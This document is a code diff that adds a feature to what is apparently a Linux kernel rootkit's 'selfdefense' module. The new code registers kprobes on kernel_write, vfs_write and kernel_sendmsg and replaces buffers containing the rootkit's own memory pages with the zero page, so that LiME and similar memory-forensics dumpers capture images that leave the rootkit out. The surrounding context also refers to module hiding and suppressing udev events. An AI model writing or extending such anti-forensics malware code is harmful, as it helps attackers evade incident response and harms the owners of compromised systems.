@@ -8,6 +8,8 @@ Initial and poop version of singularity selfdefense.c module
 #include "../include/selfdefense.h"
 #include "../include/hide_module.h"
 #include "../include/hiding_stat.h"
+#include <linux/net.h>
+#include <linux/in.h>
 
 #define PROLOGUE_SNAP  64
 #define MAX_SNAPS      512
@@ -850,6 +852,135 @@ static void sd_copy_page_kprobe_remove(void)
     }
 }
 
+/* LiME 1.7.5 (and any kmap()-based dumper) passes the direct-map pointer of
+ * each physical page straight to a write sink: vfs_write with
+ * set_fs(KERNEL_DS) for the disk method, kernel_sendmsg(kvec) for tcp. A
+ * module that kmaps the page itself never calls copy_page/copy_mc, so the
+ * read-primitive hooks cannot see it; redact the buffer at the sinks.
+ * kernel_write/vfs_write(file, buf, count, pos): regs->si = buf,
+ * regs->dx = count. Only page-resident buffers that fit one page are
+ * redirected to the zero page (LiME always passes page-aligned <= PAGE_SIZE
+ * chunks). */
+static int notrace sd_redact_write_buf(struct pt_regs *regs)
+{
+    const void *buf = (const void *)regs->si;
+    size_t count = (size_t)regs->dx;
+    unsigned long off, phys;
+
+    if (!sd_mod_phys_count || !buf || !count)
+        return 0;
+    if (!virt_addr_valid(buf))
+        return 0;
+    off = (unsigned long)buf & ~PAGE_MASK;
+    if (count > PAGE_SIZE - off)
+        return 0;
+    phys = virt_to_phys(buf) & PAGE_MASK;
+    if (sd_is_mod_page(phys))
+        regs->si = (unsigned long)(sd_zero_page + off);
+    return 0;
+}
+
+/* The module itself writes loader_blob (module .rodata, a registered module
+ * page) through nch_kernel_write/nch_portable; those calls must pass through
+ * untouched. At kprobe entry the caller's return address is the word at
+ * regs->sp; a return address inside our own text range is a self-write. */
+static notrace bool sd_caller_is_self(struct pt_regs *regs)
+{
+    unsigned long ret_ip = 0;
+
+    if (regs && regs->sp)
+        ret_ip = READ_ONCE(*(unsigned long *)regs->sp);
+    return nch_self(ret_ip);
+}
+
+static int notrace sd_kernel_write_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    if (sd_caller_is_self(regs))
+        return 0;
+    return sd_redact_write_buf(regs);
+}
+
+static int notrace sd_vfs_write_pre(struct kprobe *p, struct pt_regs *regs)
+{
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
+    /* Normal user writes pass a user pointer and USER_DS; only the old
+     * set_fs(KERNEL_DS) kernel-writer pattern (LiME 1.7.5 disk method) can
+     * hand vfs_write a direct-map kernel pointer. */
+    if (!segment_eq(get_fs(), KERNEL_DS))
+        return 0;
+#endif
+    if (sd_caller_is_self(regs))
+        return 0;
+    return sd_redact_write_buf(regs);
+}
+
+/* kernel_sendmsg(sock, msg, vec, num, size): a normal C function, so the
+ * args are di, si, dx, cx (NOT the syscall ABI r10). LiME sends one kvec
+ * pointing at the mapped page. */
+static int notrace sd_kernel_sendmsg_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct kvec *vec = (struct kvec *)regs->dx;
+    size_t num = (size_t)regs->cx;
+    const void *buf;
+    unsigned long off, phys;
+
+    if (!sd_mod_phys_count || num != 1 || !vec)
+        return 0;
+    if (sd_caller_is_self(regs))
+        return 0;
+    buf = vec->iov_base;
+    if (!buf || !vec->iov_len || vec->iov_len > PAGE_SIZE)
+        return 0;
+    if (!virt_addr_valid(buf))
+        return 0;
+    off = (unsigned long)buf & ~PAGE_MASK;
+    if (vec->iov_len > PAGE_SIZE - off)
+        return 0;
+    phys = virt_to_phys(buf) & PAGE_MASK;
+    if (sd_is_mod_page(phys))
+        vec->iov_base = (void *)(sd_zero_page + off);
+    return 0;
+}
+
+static struct kprobe sd_write_kp[3];
+static int sd_write_kp_active[3];
+
+static void sd_write_kprobe_install_one(int idx, const char *sym,
+                                        int (*pre)(struct kprobe *,
+                                                   struct pt_regs *))
+{
+    unsigned long addr = (unsigned long)resolve_sym(sym);
+
+    if (!addr)
+        return;
+    memset(&sd_write_kp[idx], 0, sizeof(sd_write_kp[idx]));
+    sd_write_kp[idx].pre_handler = pre;
+    sd_write_kp[idx].addr        = (kprobe_opcode_t *)addr;
+    if (register_kprobe(&sd_write_kp[idx]) == 0)
+        sd_write_kp_active[idx] = 1;
+}
+
+static void sd_lime_write_install(void)
+{
+    sd_write_kprobe_install_one(0, "kernel_write", sd_kernel_write_pre);
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
+    sd_write_kprobe_install_one(1, "vfs_write", sd_vfs_write_pre);
+#endif
+    sd_write_kprobe_install_one(2, "kernel_sendmsg", sd_kernel_sendmsg_pre);
+}
+
+static void sd_lime_write_remove(void)
+{
+    int i;
+
+    for (i = 0; i < 3; i++) {
+        if (sd_write_kp_active[i]) {
+            unregister_kprobe(&sd_write_kp[i]);
+            sd_write_kp_active[i] = 0;
+        }
+    }
+}
+
 /* v8.12 (SD-8): suppress kobject_uevent_env for our module kobject so
  * udevadm never sees the KOBJ_ADD / KOBJ_REMOVE events that
  * do_init_module / kobject_del fire during the 20-ms hide window. */
@@ -1003,6 +1134,7 @@ notrace int selfdefense_init(void)
      * does not exist before 5.8, so LiME <5.8 uses copy_page). */
     sd_init_mod_pages();
     sd_copy_page_kprobe_install();
+    sd_lime_write_install();
     return 0;
 #else
     int err;
@@ -1046,6 +1178,7 @@ notrace int selfdefense_init(void)
     /* LiME <5.8 uses copy_page (no copy_mc_to_kernel yet). */
     sd_copy_page_kprobe_install();
 #endif
+    sd_lime_write_install();
 
     sd_poison_iomem();
 
@@ -1058,6 +1191,7 @@ notrace void selfdefense_exit(void)
     sd_restore_iomem();
     sd_copy_mc_kprobe_remove();
     sd_copy_page_kprobe_remove();
+    sd_lime_write_remove();
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
     sd_kret_remove_one(&sd_kret_kallsyms, &sd_kret_kallsyms_active);
     sd_kret_remove_one(&sd_kret_module_addr, &sd_kret_module_addr_active);
